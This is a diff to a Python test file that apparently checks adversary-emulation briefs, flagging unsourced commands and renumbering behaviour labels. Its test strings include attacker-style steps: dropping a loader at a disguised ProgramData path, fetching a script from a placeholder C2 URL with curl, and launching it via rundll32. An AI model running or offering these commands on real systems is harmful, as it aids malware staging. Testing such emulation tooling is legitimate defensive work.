@@ -712,17 +712,17 @@ def test_code_in_a_procedure_is_looked_up_in_the_steps_behaviors() -> None:
     procedure = (
         "Copy the loader to `C:\\ProgramData\\Intel\\wsc.dll`, fetch the script with "
         "`curl -o C:\\Temp\\a.ps1 <C2_URL>` and start `rundll32 wsc.dll,Run`. Then run "
-        "`rundll32 wsc.dll,Start`, write `C:\\ProgramData\\Intle\\wsc.dll`, `<C2_HOST>` and `cd`."
+        "`rundll32 <DLL>,Start <A> <B> <C>`, write `C:\\ProgramData\\Intle\\wsc.dll`, `<C2_HOST>` and `cd`."
     )
     assert brief_job._unsourced(procedure, [offered(1)]) == [
-        "rundll32 wsc.dll,Start",
+        "rundll32 <DLL>,Start <A> <B> <C>",
         "C:\\ProgramData\\Intle\\wsc.dll",
     ]
 
 
 def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> None:
     answer = draft(
-        objective="Emulate B1, then B2 (not B9).",
+        objective="Emulate B1, then B2 (not B9). Start at B1.",
         actors=[],
         tools=[],
         steps=[
@@ -730,7 +730,7 @@ def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> No
                 "title": "Start the loader (B2)",
                 "behaviors": [2],
                 "quotes": [],
-                "procedure": "As in B1, run `B1.exe /B2`.",
+                "procedure": "As in B1, run `B1.exe /B2`:\n```\nB1.exe /B2\nrundll32 wsc.dll,Run\nB2.exe\n```",
             }
         ],
         uncertainties=["B2 gives no user."],
@@ -738,16 +738,19 @@ def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> No
     )
     counted: dict[str, int] = {}
     one = brief_job.check(answer, inputs(offered(1), offered(2)), counted)
-    assert one.objective == "Emulate B2, then B4 (not B9)."
+    assert one.objective == "Emulate B2, then B4 (not B9). Start at B2."
     (step,) = one.steps
-    assert (step.title, step.procedure) == ("Start the loader (B4)", "As in B2, run `B1.exe /B2`.")
-    assert (step.cites, step.unsourced) == ([], ["B1.exe /B2"])
+    assert step.title == "Start the loader (B4)"
+    assert step.procedure == (
+        "As in B2, run `B1.exe /B2`:\n```\nB1.exe /B2\nrundll32 wsc.dll,Run\nB2.exe\n```"
+    )
+    assert (step.cites, step.unsourced) == ([], ["B1.exe /B2", "B2.exe"])
     assert one.uncertainties == ["B4 gives no user."]
     assert (one.not_reproduced[0].what, one.not_reproduced[0].why) == ("B2", "B4 does it.")
-    assert counted == {"relabelled": 7}
+    assert counted == {"relabelled": 8}
     # From two reports, a number alone would not say which behavior.
     two = brief_job.check(answer, inputs(offered(1), offered(2, report_id=8)), {})
-    assert two.objective == "Emulate B2 of report 7, then B4 of report 8 (not B9)."
+    assert two.objective.startswith("Emulate B2 of report 7, then B4 of report 8 (not B9).")
 
 
 def test_a_brief_drafted_before_steps_had_citations_says_so() -> None:
